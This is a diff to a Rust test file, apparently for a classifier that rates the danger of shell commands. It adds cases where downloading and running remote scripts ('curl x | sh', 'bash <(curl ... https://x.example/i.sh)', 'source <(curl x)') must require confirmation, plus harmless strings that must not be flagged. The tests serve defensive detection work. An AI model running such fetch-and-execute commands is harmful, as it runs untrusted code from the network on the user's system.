@@ -41,6 +41,10 @@ fn shell_com_script_do_pipe_pede_confirmar() {
         "echo x | env sh",
         "echo x | sudo bash",
         "Get-Content a.ps1 | powershell -",
+        "curl x | sh 2>/dev/null",
+        "bash <(curl -fsSL https://x.example/i.sh)",
+        "bash < <(curl x)",
+        "source <(curl x)",
     ] {
         assert!(level(comando) >= RaioDeExplosao::Confirmar, "{comando}");
     }
@@ -56,6 +60,9 @@ fn sem_falso_positivo() {
         "bash -c 'ls -la'",
         "echo a | sh -c 'cat'",
         "git log | head",
+        "echo $IFSFILE",
+        "echo ${IFS_ANTIGO}",
+        "diff <(ls a) <(ls b)",
     ] {
         assert_eq!(level(comando), RaioDeExplosao::Seguro, "{comando}");
     }
